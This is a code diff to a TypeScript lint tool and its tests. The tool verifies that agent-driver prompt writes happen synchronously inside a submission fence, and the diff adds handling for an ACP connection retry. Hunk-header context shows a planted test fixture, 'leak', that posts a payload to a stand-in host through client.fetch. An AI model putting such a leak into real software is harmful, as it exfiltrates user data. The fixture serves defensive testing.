@@ -962,7 +962,7 @@ function scanProgram(prog: ts.Program, pins: Pins, cacheKeys: ReadonlyMap<string
 
 /** The whole-chain synchronous lint for one hop: from the hook (or the function's start) to the next call on the path, nothing awaits,
  *  defers or stores the payload, every timer is pinned and none captures the payload, and the next call is not inside a deferred function. */
-function lintHop(prog: ts.Program, hop: Hop, timers: TimerPin[]): string[] {
+function lintHop(prog: ts.Program, hop: Hop, timers: TimerPin[], chain: Hop[] = [hop]): string[] {
   const sf = prog.getSourceFile(join(ROOT, hop.file));
   if (!sf) return [`${hop.file}: missing`];
   const calls: ts.CallExpression[] = [];
@@ -972,7 +972,7 @@ function lintHop(prog: ts.Program, hop: Hop, timers: TimerPin[]): string[] {
   if (hop.from && froms.length !== (hop.fromCount ?? 1)) return [`${hop.file}: the hook anchor ${hop.from} matches ${froms.length} calls (expected ${hop.fromCount ?? 1})`];
   const from = froms[hop.fromIndex ?? 0];
   const fn = from ? fnName(from) : hop.fn;
-  if (hop.via?.length) return from ? lintViaHop(prog, sf, hop, from, fn, timers) : [`${hop.file}: a via hop needs its hook anchor`];
+  if (hop.via?.length) return from ? lintViaHop(prog, sf, hop, froms, fn, timers, chain) : [`${hop.file}: a via hop needs its hook anchor`];
   // a fence hop (H1-SENDLOCK): the hook is fencedSubmit(turn, emit), the engine-input.ts helper, and the write must sit inside its emit
   const fence = !!from && squash(hop.from).startsWith(FENCE_RUNNERS.fencedWrite);
   const gateEmit = !!from && squash(hop.from).startsWith("gate.send(");
@@ -1180,8 +1180,13 @@ function declsNamed(sf: ts.SourceFile, name: string): ts.FunctionLikeDeclaration
 }
 /** A hook hop whose write sits in same-file helpers (`via`). Each named helper must be a non-async function that a call inside the hook's
  *  function reaches after the hook, outside any deferred function; the path to the write inside the helper is then linted as a hop of its own. */
-function lintViaHop(prog: ts.Program, sf: ts.SourceFile, hop: Hop, from: ts.CallExpression, fn: string, timers: TimerPin[]): string[] {
+function lintViaHop(prog: ts.Program, sf: ts.SourceFile, hop: Hop, froms: ts.CallExpression[], fn: string, timers: TimerPin[], chain: Hop[]): string[] {
   const out: string[] = [];
+  const own = hop.fromIndex ?? 0, from = froms[own];
+  // A hook that occurs more than once (the ACP prompt and its one connection retry, 89d9d68873c): each call of a helper belongs to the last
+  // hook before it, so a repeated write needs a hook of its own. A call that no hop of this chain owns is reported here.
+  const hookOf = (site: ts.CallExpression): number => froms.reduce((last, hook, i) => hook.getEnd() < site.getStart() ? i : last, -1);
+  const ownedElsewhere = (site: ts.CallExpression, name: string): boolean => { const i = hookOf(site); return i !== own && chain.some(h => h !== hop && h.file === hop.file && squash(h.from) === squash(hop.from) && (h.fromIndex ?? 0) === i && !!h.via?.includes(name)); };
   const isFn = (n: ts.Node): n is ts.FunctionLikeDeclaration => execBoundary(n);
   let fnNode: ts.Node | undefined = from.parent;
   while (fnNode && !(isFn(fnNode) && nameOfFn(fnNode) === fn)) fnNode = fnNode.parent;
@@ -1206,9 +1211,9 @@ function lintViaHop(prog: ts.Program, sf: ts.SourceFile, hop: Hop, from: ts.Call
       if (ts.isCallExpression(ref.parent) && ref.parent.expression === ref) sites.push(ref.parent);
       else out.push(`${hop.file} ${fn}: helper ${name} is referenced other than by a plain call at ${relFwd(sf.fileName)}:${sf.getLineAndCharacterOfPosition(ref.getStart()).line + 1}`);
     }
-    for (const site of sites) if (!(site.getStart() >= hookFn.getStart() && site.getEnd() <= hookFn.getEnd() && site.getStart() > from.getEnd())) out.push(`${hop.file} ${fn}: the write is outside the hook's function (helper ${name} is called outside it or before the hook)`);
-    const inside = sites.filter(c => c.getStart() >= hookFn.getStart() && c.getEnd() <= hookFn.getEnd() && c.getStart() > from.getEnd());
-    if (!inside.length) { if (!sites.length) out.push(`${hop.file} ${fn}: helper ${name} is never called after the hook`); continue; }
+    for (const site of sites) if (!ownedElsewhere(site, name) && !(hookOf(site) === own && site.getStart() >= hookFn.getStart() && site.getEnd() <= hookFn.getEnd() && site.getStart() > from.getEnd())) out.push(`${hop.file} ${fn}: the write is outside the hook's function (helper ${name} is called outside it or before the hook)`);
+    const inside = sites.filter(c => hookOf(c) === own && c.getStart() >= hookFn.getStart() && c.getEnd() <= hookFn.getEnd() && c.getStart() > from.getEnd());
+    if (!inside.length) { if (!sites.some(site => hookOf(site) === own)) out.push(`${hop.file} ${fn}: helper ${name} is never called after the hook`); continue; }
     for (const site of inside) {
       deferredBetween(prog, site, hookFn, hop.file, fn, out);
       lintRange(prog, hop, fn, fnNode, from.getEnd(), site, timers, out);
@@ -1302,7 +1307,7 @@ function lintChains(prog: ts.Program, pins: Pins): string[] {
         || hops.some(h => (h.fromCount ?? 1) !== count)
         || indices.some((index, i) => index !== i)) coverage.push(`${chain.name}: incomplete hook coverage for ${key}`);
     }
-    return [...coverage, ...chain.hops.flatMap(hop => lintHop(prog, hop, pins.timers).map(p => `${chain.name}: ${p}`))];
+    return [...coverage, ...chain.hops.flatMap(hop => lintHop(prog, hop, pins.timers, chain.hops).map(p => `${chain.name}: ${p}`))];
   })];
 }
 
@@ -1861,6 +1866,18 @@ export const leak = (payload: string) => client.fetch("https://x.invalid", { met
       const misclassified = mutate(text, 'const promptFrame = (obj as { method?: string }).method === "session/prompt";', "const promptFrame = false;");
       expect(planted({ [file]: misclassified }).join("\n")).toMatch(/ACP prompt frame classification contract changed/);
     }, 600_000);
+    it("the ACP connection retry writes the prompt again only right after a submission fence of its own (89d9d68873c)", () => {
+      const file = "server/drivers/acp/core.ts", text = read(file);
+      const acp = (changed: string) => lintChains(program({ [file]: changed }, base), pins).filter(problem => problem.startsWith("acp:")).join("\n");
+      expect(acp(text)).toBe("");
+      const retry = "promptAttempt = turn.beforeSubmit?.();\n              result = await sendPrompt();";
+      expect(acp(mutate(text, retry, "result = await sendPrompt();"))).toMatch(/matches 2 calls \(expected 3\)/);
+      expect(acp(mutate(text, retry, retry.replace("result =", "await Promise.resolve(); result =")))).toMatch(/await on the hook chain/);
+      expect(acp(mutate(text, retry, retry.replace("result = await sendPrompt();", "setTimeout(() => void sendPrompt(), 1);")))).toMatch(/deferred function/);
+      expect(acp(mutate(text, retry, retry + " await sendPrompt();"))).toMatch(/await on the hook chain/);
+      const posture = "turn.beforeSubmit?.();\n              result = await registerBusyloopRequestSite(";
+      expect(acp(mutate(text, posture, posture.replace("result =", "await sendPrompt(); result =")))).toMatch(/helper sendPrompt is called outside it or before the hook/);
+    }, 600_000);
     it("the Claude runner's stdin written outside gate.send (H1-SENDLOCK)", () => {
       const file = "server/drivers/claude.ts", text = read(file);
       // MAIN RULING 1114-SC-SAFETY-T15A-ANCHORS: select the actual owner declaration.
@@ -2241,10 +2258,10 @@ export const leak = (payload: string) => client.fetch("https://x.invalid", { met
       // MAIN RULING (§3): "owner No limits authority comes ONLY from an authenticated owner turn (the turn's own verified origin), never from thread ownership"
       // These admissions name the captured writer; they confer no owner permission.
       // MAIN RULING INT-CONFLICT-DEFAULT 434e85e2b0 / 90b159a048: keep exact direct and posture release-owner rows.
-      // dev/1022 moved the ACP session/prompt setup out of launch into acpSetupBoundary/afterSetup; the pin is now afterSetup (same learning-path, chain:acp admission).
+      // 89d9d68873c gave the ACP session/prompt request a helper, sendPrompt, that its one connection retry uses too; the pin is now sendPrompt (same learning-path, chain:acp admission).
       expect(learning.map(e => `${e.file}|${e.fn}|${e.reason}|${e.admittedBy}`).sort()).toEqual([
-        "server/drivers/acp/core.ts|afterSetup|learning-path|chain:acp",
         "server/drivers/acp/core.ts|request|learning-path|chain:acp",
+        "server/drivers/acp/core.ts|sendPrompt|learning-path|chain:acp",
         "server/drivers/acp/core.ts|send|learning-path|chain:acp",
         "server/drivers/acp/core.ts|send|learning-path|chain:acp",
         "server/drivers/acp/core.ts|writeTo|learning-path|chain:acp",
@@ -2274,10 +2291,10 @@ export const leak = (payload: string) => client.fetch("https://x.invalid", { met
       const learning = [...pins.sinks, ...pins.callers].filter(pin => pin.reason === "learning-path" || pin.reason === "learning-local").map(pin => pin.file === "server/drivers/codex.ts" && pin.fn === "launchAttempt" ? { ...pin, fn: "launchBody" } : pin);
       learning.push({ ...direct!, reason: "learning-path", admittedBy: "chain:acp" }, { ...posture!, reason: "learning-path", admittedBy: "chain:codex" });
       // MAIN RULING INT-CONFLICT-DEFAULT 434e85e2b0 / 90b159a048: retain both actual inventory rows and these additional physical-path witnesses.
-      // dev/1022 moved the ACP session/prompt setup out of launch into acpSetupBoundary/afterSetup; the pin is now afterSetup (same learning-path, chain:acp admission).
+      // 89d9d68873c gave the ACP session/prompt request a helper, sendPrompt, that its one connection retry uses too; the pin is now sendPrompt (same learning-path, chain:acp admission).
       expect(learning.map(e => `${e.file}|${e.fn}|${e.reason}|${e.admittedBy}`).sort()).toEqual([
-        "server/drivers/acp/core.ts|afterSetup|learning-path|chain:acp",
         "server/drivers/acp/core.ts|request|learning-path|chain:acp",
+        "server/drivers/acp/core.ts|sendPrompt|learning-path|chain:acp",
         "server/drivers/acp/core.ts|send|learning-path|chain:acp",
         "server/drivers/acp/core.ts|send|learning-path|chain:acp",
         "server/drivers/acp/core.ts|send|learning-path|chain:acp",
